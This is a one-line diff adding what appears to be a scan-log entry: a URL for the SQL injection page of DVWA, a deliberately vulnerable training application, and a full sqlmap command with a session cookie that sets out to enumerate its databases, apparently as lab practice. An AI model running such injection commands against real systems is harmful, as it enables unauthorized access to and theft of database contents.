@@ -1,0 +1,1 @@
+http://32.192.82.159/DVWA/vulnerabilities/sqli/?id=1&Submit=Submit (GET)  # /usr/bin/sqlmap -u http://32.192.82.159/DVWA/vulnerabilities/sqli/?id=1&Submit=Submit "--cookie=PHPSESSID=pks4vks161csuv8rrrrgd4dr6r; security=low" --batch --dbs --threads=1 --output-dir=./hasil_20260705_215401/sqlmap
